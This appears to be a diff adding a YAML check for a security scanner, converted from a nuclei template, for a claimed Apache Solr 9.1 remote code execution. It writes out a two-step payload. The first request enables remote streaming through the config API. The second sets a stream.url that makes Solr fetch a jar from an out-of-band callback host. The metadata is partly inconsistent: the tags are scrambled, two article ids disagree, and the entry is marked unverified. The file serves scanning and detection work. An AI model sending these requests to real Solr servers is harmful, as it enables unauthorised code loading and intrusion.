@@ -1,0 +1,84 @@
+Id:
+VulnIde: 'vuln-Tss-7824'
+Name: 'Apache Solr 9.1 RCE'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/solr/gettingstarted_shard1_replica_n1/config'
+    Headers: |-
+      Content-Type: application/json
+    PostData: |-
+      {  "set-property" : {"requestDispatcher.requestParsers.enableRemoteStreaming":true}}
+    Remark: 'nuclei 语料原始请求（已归一化）'
+  - Method: POST
+    Url: '/solr/gettingstarted_shard2_replica_n1/debug/dump?param=ContentStreams'
+    Headers: |-
+      Accept: */*
+      Content-Type: multipart/form-data; boundary=------------------------5897997e44b07bf9
+    PostData: |-
+      --------------------------5897997e44b07bf9
+      Content-Disposition: form-data; name="stream.url"
+      
+      jar:http://{{interactsh-url}}/test.jar?!/Test.class
+      --------------------------5897997e44b07bf9--
+    Remark: 'nuclei 语料原始请求（已归一化）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: all
+    Condition: contains_any
+    Content: |-
+      http
+  - MatchType: text
+    ResponseIndex: -1
+    Target: all
+    Condition: contains_any
+    Content: |-
+      User-Agent: Java
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Apache Solr 9.1 RCE
+  
+  【复现要点】附件为 nuclei 格式 POC（xsssql/aid-19575），请求与匹配规则由 nuclei 模板归一化转换：请求序列 2 步，匹配规则 2 条。标签：s,o,l,r,,,a,p,a
+  
+  【判定依据】nuclei matchers 转换，命中条件见 MatchRules。
+  【语料来源】xsssql（xsssql/aid-19575）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=119575
+PocType: yaml
+PocNum: 2
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Apache Solr 9.1 RCE
+    Description: |
+      【语料描述】Apache Solr 9.1 RCE
+      
+      【复现要点】附件为 nuclei 格式 POC（xsssql/aid-19575），请求与匹配规则由 nuclei 模板归一化转换：请求序列 2 步，匹配规则 2 条。标签：s,o,l,r,,,a,p,a
+      
+      【判定依据】nuclei matchers 转换，命中条件见 MatchRules。
+      【语料来源】xsssql（xsssql/aid-19575）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Apache Solr 9.1 RCE
+    Description: |
+      [Corpus] Apache Solr 9.1 RCE (xsssql aid-19575). Converted from a nuclei-format POC attached to the article; 2 normalized request step(s) and 2 matcher rule(s). Tags: s,o,l,r,,,a,p,a.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
